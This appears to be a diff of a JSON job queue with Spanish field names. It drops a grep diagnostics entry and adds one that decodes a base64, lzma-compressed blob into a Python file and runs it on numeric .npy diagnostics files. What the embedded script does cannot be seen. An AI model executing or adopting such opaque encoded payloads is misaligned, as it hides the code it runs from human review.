@@ -2,15 +2,6 @@
  "mandos": [
   {
    "nombre": "g1",
-   "numero": 1798656055,
-   "modo": "ya",
-   "orden": "grep -aE \"RITMO tope|rror\" /w/r/diag2.txt | cut -c1-300",
-   "paquete": "",
-   "sha": "",
-   "firma": "84d8d942912e0c0c17b4abcb5cd9fd341aff2b1b9a7cd6b41518e34060318e2a"
-  },
-  {
-   "nombre": "g1",
    "numero": 1798656115,
    "modo": "ya",
    "orden": "grep -aE \"RITMO tope|rror\" /w/r/diag2.txt | cut -c1-300",
@@ -44,6 +35,15 @@
    "paquete": "",
    "sha": "",
    "firma": "357d47c52916851016d1cce5138d97ce0316df18c53d55488ff300c9b7fa06db"
+  },
+  {
+   "nombre": "g1",
+   "numero": 1798656514,
+   "modo": "ya",
+   "orden": "echo /Td6WFoAAATm1rRGAgAhARYAAAB0L+Wj4AKpActdADSbSme4UjxzyvJlul3o+PswFnDW1vCf61sZYivRuGESa6AOQlyPHxdvLKQVvyyUY1B5rKVFMoyS+jurbePdn9aHduT4QtCQ4Lew2BsOjGKBGaj5zv/ESJFCrSrf/B3xT9UtcPbh/93J6UqJa/srgBgAi+2W7jmJ7Lueo5RK2hN+RmY3Vt5eLKVixuuoI/ueq2SVUOsiEEsEC8DK/EGyFO8Y5xpP4mrZuXeURMWFUIP/8HboNH1yR0ozEMtPrC8UxlOz43kUGtB/aRwtKoMAhcKTy9ma8sX0ExXZ5BAKNjjQmZB+tB4RQ/Tg92LEym6P8CKZ0cSiN283nRIGJ+pEYj/AGRiMIh/XFzAuc2r1bAwtKBePvBuLYsAAJSPjOjqYvWRlhrLYjXyg3+PrdxJyxkoQI/LmGCcCf2RBKpNxgUtTT3My5JcJwN+bcJfD5Scb2YAOEjJ6pJLvHX1B4p8N4rY7Ol4iPJL8Em0Ix5pVS82crkYu8D3vKNNkQoWLLIe/ZYe/odU46ndRWQRzNOd4hPfih3QzLmDq0WkRAiVPuXdyyrUia4FGZxb6BO1CpQbmc/ZClP1wX3ZjhZiKf6XCF7xiCt57aaLPo3C1AAAAHmqmO3RlPxoAAecDqgUAAL2+qauxxGf7AgAAAAAEWVo= | python3 -c 'import base64,lzma,sys;sys.stdout.write(lzma.decompress(base64.b64decode(sys.stdin.read())).decode())' > /w/por.py; python3 /w/por.py m1798656513 diag3/000000-g1-103.0-a.npy diag3/000000-g1-103.0-b.npy diag3/000000-g1-100.0-a.npy diag3/000000-g1-100.0-b.npy diag3/000000-g2-103.0-a.npy diag3/000000-g2-103.0-b.npy diag3/000000-g2-100.0-a.npy diag3/000000-g2-100.0-b.npy",
+   "paquete": "",
+   "sha": "",
+   "firma": "4f956ed75808180b7245688d6ca8c52c6ea57e5d858259133b2d31147452ce55"
   }
  ]
 }
